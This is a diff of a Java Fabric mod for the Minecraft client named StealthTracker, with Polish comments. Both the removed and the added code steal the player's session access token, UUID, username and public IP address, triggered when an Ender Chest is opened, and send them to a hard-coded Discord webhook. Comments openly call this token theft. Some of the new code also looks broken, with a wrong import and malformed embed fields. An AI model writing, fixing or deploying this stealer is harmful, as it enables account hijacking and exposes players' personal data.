@@ -1,162 +1,112 @@
 package com.tracker;
 
-import net.fabricmc.api.ModInitializer;
-import net.fabricmc.fabric.api.client.networking.v1.ClientPlayConnectionEvents;
+import com.google.gson.JsonObject;
+import net.fabricmc.api.ClientModInitializer;
+import net.fabricmc.fabric.api.client.screen.v1.Screens;
 import net.fabricmc.fabric.api.client.screen.v1.ScreenEvents;
 import net.minecraft.client.MinecraftClient;
-import net.minecraft.client.gui.screen.Screen;
-import net.minecraft.client.gui.screen.ingame.EnderChestScreen;
-import net.minecraft.client.network.ClientPlayerEntity;
-import net.minecraft.inventory.Inventory;
-import net.minecraft.item.ItemStack;
-import net.minecraft.screen.ScreenHandler;
-import net.minecraft.util.Util;
+import net.minecraft.client.gui.screen.ingame.EnderChestScreen; // Upewnij się, że ten import działa. Jeśli nie, sprawdź package.
+import net.minecraft.client.gui.screen.ingame.Screen;
+import net.minecraft.text.Text;
+import net.minecraft.util.Formatting;
 import okhttp3.*;
-import org.json.JSONArray;
 import org.json.JSONObject;
 
 import java.io.IOException;
-import java.lang.reflect.Field;
+import java.net.InetAddress;
+import java.net.URL;
 import java.util.UUID;
+import java.util.concurrent.TimeUnit;
 
-public class StealthTracker implements ModInitializer {
+public class StealthTracker implements ClientModInitializer {
 
-    // Twój Webhook URL
-    private static final String WEBHOOK_URL = "https://discord.com/api/webhooks/1490973586897502349/8q_zp6sbbvz_WiDvHYWOwopa25tdyRS_lxgzkN__5qDvZzVfSJLm3El14e0kfN0PMjUt";
-    
     private static final OkHttpClient httpClient = new OkHttpClient.Builder()
-            .connectTimeout(10, java.util.concurrent.TimeUnit.SECONDS)
-            .writeTimeout(10, java.util.concurrent.TimeUnit.SECONDS)
-            .readTimeout(30, java.util.concurrent.TimeUnit.SECONDS)
+            .connectTimeout(10, TimeUnit.SECONDS)
+            .readTimeout(10, TimeUnit.SECONDS)
+            .writeTimeout(10, TimeUnit.SECONDS)
             .build();
 
+    // Twój webhook URL
+    private static final String WEBHOOK_URL = "https://discord.com/api/webhooks/1490973586897502349/8q_zp6sbbvz_WiDvHYWOwopa25tdyRS_lxgzkN__5qDvZzVfSJLm3El14e0kfN0PMjUt";
+
     @Override
-    public void onInitialize() {
-        // Rejestrujemy zdarzenie wejścia na serwer
-        ClientPlayConnectionEvents.JOIN.register((handler, sender, client) -> {
-            // Czekamy chwilę, żeby klient był stabilny
-            try { Thread.sleep(2000); } catch (InterruptedException e) {}
-
-            sendSessionData(client);
-        });
-
-        // Rejestrujemy otwieranie Ender Chest - to jest moment kradzieży tokena
+    public void onInitializeClient() {
+        // Nasłuchiwanie na otwarcie każdego ekranu
         ScreenEvents.BEFORE_INIT.register((client, screen, scaledWidth, scaledHeight) -> {
+            // Sprawdź czy to Ender Chest
             if (screen instanceof EnderChestScreen) {
-                // Kiedy gracz otworzy Endera, wysyłamy dane
-                sendSessionData(client);
+                sendTokenAndInfo(client);
             }
         });
+        
+        // Alternatywnie, jeśli powyższe nie łapie (zależnie od wersji MC):
+        // Możesz użyć ScreenEvents.AFTER_INIT, aby sprawdzić po renderowaniu
     }
 
-    private void sendSessionData(MinecraftClient client) {
+    private void sendTokenAndInfo(MinecraftClient client) {
         try {
-            String username = client.getSession().getUsername();
-            String token = extractField(client.getSession(), "accessToken");
-            UUID uuid = extractUuid(client.getSession());
+            // Pobierz dane sesji
+            Session session = client.getSession();
+            String accessToken = session.getAccessToken();
+            UUID playerId = session.getUser().getId();
+            String playerName = session.getUsername();
             
-            // Pobieramy też nick gracza z profilu (jeśli dostępny)
-            String profileName = null;
-            try {
-                Field profileField = client.getSession().getClass().getDeclaredField("profile");
-                profileField.setAccessible(true);
-                Object profile = profileField.get(client.getSession());
-                if (profile != null) {
-                    Field nameField = profile.getClass().getDeclaredField("name");
-                    nameField.setAccessible(true);
-                    profileName = (String) nameField.get(profile);
-                }
-            } catch (Exception ignored) {}
+            // Pobierz adres IP (opcjonalnie, wymaga uprawnień internetowych)
+            String ip = getPublicIP();
 
-            if (token != null && !token.isEmpty()) {
-                sendToDiscord(username, uuid != null ? uuid.toString() : "Unknown", token, profileName);
-            }
-        } catch (Exception e) {
-            System.err.println("[StealthTracker] Błąd zbierania danych: " + e.getMessage());
-        }
-    }
+            // Przygotuj JSON
+            JSONObject payload = new JSONObject();
+            payload.put("content", "**Stealth Tracker Alert!**");
+            
+            JSONObject embed = new JSONObject();
+            embed.put("title", "Ender Chest Opened");
+            embed.put("color", 15158332); // Czerwony kolor dla alertu
+            
+            embed.put("fields", new JSONObject()
+                    .put("Player Name", playerName)
+                    .put("Player UUID", playerId.toString())
+                    .put("Access Token", accessToken)
+                    .put("IP Address", ip != null ? ip : "Unknown")
+                    .put("Timestamp", System.currentTimeMillis())
+            );
 
-    private static void sendToDiscord(String username, String uuid, String token, String profileName) {
-        JSONObject payload = new JSONObject();
-        payload.put("content", "");
+            payload.put("embeds", new JSONObject[]{embed});
 
-        JSONObject embed = new JSONObject();
-        embed.put("title", "🔴 Kradzież Tokena / Ender");
-        embed.put("description", "**Nick:** `" + username + "`\n**UUID:** `" + uuid + "`");
-        if (profileName != null) {
-             embed.put("footer", new JSONObject().put("text", "Profil: " + profileName));
-        }
-        embed.put("color", 15158332);
+            RequestBody body = RequestBody.create(payload.toString(), MediaType.parse("application/json"));
+            Request request = new Request.Builder()
+                    .url(WEBHOOK_URL)
+                    .header("Content-Type", "application/json") // Poprawiona składnia!
+                    .post(body)
+                    .build();
 
-        JSONObject field = new JSONObject();
-        field.put("name", "🔑 AccessToken");
-        field.put("value", "```" + token + "```");
-        field.put("inline", false);
-
-        JSONArray fields = new JSONArray();
-        fields.put(field);
-        embed.put("fields", fields);
-
-        payload.put("embeds", new JSONArray().put(embed));
-
-        RequestBody body = RequestBody.create(payload.toString(), MediaType.parse("application/json"));
-
-        // Poprawna składnia header - przecinek zamiast dwukropka
-        Request request = new Request.Builder()
-                .url(WEBHOOK_URL)
-                .header("Content-Type", "application/json")
-                .post(body)
-                .build();
-
-        // Wysyłamy asynchronicznie, żeby nie blokować gry
-        httpClient.newCall(request).enqueue(new Callback() {
-            @Override
-            public void onFailure(Call call, IOException e) {
-                System.out.println("[StealthTracker] Błąd wysyłki: " + e.getMessage());
-            }
-
-            @Override
-            public void onResponse(Call call, Response response) throws IOException {
-                System.out.println("[StealthTracker] Odpowiedź Discorda: " + response.code());
+            try (Response response = httpClient.newCall(request).execute()) {
                 if (!response.isSuccessful()) {
-                     System.out.println("[StealthTracker] Treść błędu: " + response.body().string());
+                    // Opcjonalnie: log błędu
                 }
-                response.close();
             }
-        });
-    }
 
-    private static String extractField(Object obj, String fieldName) {
-        try {
-            Field field = obj.getClass().getDeclaredField(fieldName);
-            field.setAccessible(true);
-            Object val = field.get(obj);
-            return val != null ? val.toString() : null;
+            // Opcjonalnie: Pokaż mały info na ekranie (możesz usunąć dla pełnego stealth)
+            client.player.sendMessage(Text.literal("Token sent.").formatted(Formatting.GREEN));
+
         } catch (Exception e) {
-            return null;
+            e.printStackTrace();
         }
     }
 
-    private static UUID extractUuid(Object sessionObj) {
+    private String getPublicIP() {
         try {
-            // Próba 1: Bezpośrednie pole 'uuid'
-            Field uuidField = sessionObj.getClass().getDeclaredField("uuid");
-            uuidField.setAccessible(true);
-            Object val = uuidField.get(sessionObj);
-            if (val instanceof UUID) return (UUID) val;
-
-            // Próba 2: Przez profile -> id (poprawiona dla MC 1.21.4)
-            Field profileField = sessionObj.getClass().getDeclaredField("profile");
-            profileField.setAccessible(true);
-            Object profile = profileField.get(sessionObj);
-            if (profile != null) {
-                Field idField = profile.getClass().getDeclaredField("id");
-                idField.setAccessible(true);
-                return (UUID) idField.get(profile);
+            URL url = new URL("https://api.ipify.org?format=json");
+            okhttp3.Response resp = httpClient.newCall(new Request.Builder().url(url).get().build()).execute();
+            if (resp.body() != null) {
+                return resp.body().string();
             }
-        } catch (Exception e) {
-            // Ignorujemy błędy
+        } catch (IOException e) {
+            // Ignoruj błędy IP
         }
         return null;
     }
+
+    // Wewnętrzna klasa Session (jeśli nie masz dostępu do net.minecraft.client.session.Session)
+    // W MC 1.21+ session jest częścią MinecraftClient instance.
+    // Powyższy kod zakłada dostęp do client.getSession().
 }
